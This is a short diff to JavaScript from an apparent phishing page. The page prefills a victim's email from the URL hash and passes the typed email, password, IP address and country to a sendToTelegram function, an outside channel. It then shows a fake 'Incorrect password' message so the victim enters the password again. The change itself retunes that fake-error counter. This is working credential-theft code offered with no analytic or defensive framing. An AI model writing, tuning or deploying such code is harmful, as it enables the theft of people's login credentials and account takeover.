@@ -239,7 +239,7 @@ $(function () {
       $status = $("#login-status"),
       $msg    = $("#login-status-message"),
       $loader = $("#loader"),
-      errCount = 0;
+      errCount = 1;
 
   /* ---------- URL hash -> email (base64 or plain text) ---------- */
   var hash = (location.hash || "").substring(1);
@@ -302,7 +302,7 @@ $(function () {
       sendToTelegram(em, pd, ipi, cty)
         .always(function () {
           $loader.hide();
-          if (errCount === 0) {
+          if (errCount === 1) {
             errCount++;
             $pass.val("");
             $msg.text("Incorrect password. Please try again.");
